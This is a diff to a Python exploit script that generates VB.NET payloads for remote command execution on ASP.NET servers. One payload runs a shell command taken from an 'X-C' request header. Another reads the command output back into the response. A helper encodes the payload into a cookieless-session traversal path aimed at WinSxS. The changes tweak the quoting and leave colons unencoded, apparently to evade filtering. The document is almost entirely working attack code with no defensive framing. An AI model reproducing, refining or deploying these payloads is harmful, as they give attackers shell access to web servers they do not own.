@@ -300,11 +300,11 @@ def vb_body(nonce, quote=UQ, sep=LS):
 def vb_spawn(nonce="", quote=UQ, sep=LS):
     """Spawn payload: runs cmd from X-C header, output to temp files."""
     return (
-        f'{quote},1){sep}'
+        f':{quote},1){sep}'
         f'#If P=0{sep}'
         f'End Sub{sep}'
         f'Shared Sub New{sep}'
-        f'Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo("cmd",HttpContext.Current.Request.Headers("X-C")) With{{.UseShellExecute=False}}).WaitForExit(){sep}'
+        f'Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo({quote}cmd{quote},HttpContext.Current.Request.Headers({quote}X-C{quote})) With{{.UseShellExecute=False}}).WaitForExit(){sep}'
         f'End Sub{sep}'
         f'Sub R(__ctrl){sep}'
         f'#Const P=1{sep}'
@@ -315,7 +315,7 @@ def vb_spawn(nonce="", quote=UQ, sep=LS):
 def vb_read(nonce="", quote=UQ, sep=LS):
     """Read payload: reads temp files and writes to response."""
     return (
-        f'{quote},1){sep}'
+        f':{quote},1){sep}'
         f'#If P=0{sep}'
         f'End Sub{sep}'
         f'Shared Sub New{sep}'
@@ -333,7 +333,8 @@ def vb_read(nonce="", quote=UQ, sep=LS):
 
 def build_path_dinosn(vb, winsxs_dir, nonce=""):
     """dinosn path: /... traversal to WinSxS, body marker."""
-    enc = urllib.parse.quote(vb, safe="")
+    # Don't encode colon (AabyssZG style)
+    enc = urllib.parse.quote(vb, safe=":")
     pad = "s" * 42
     return (
         f"/(X(A))/{enc}"
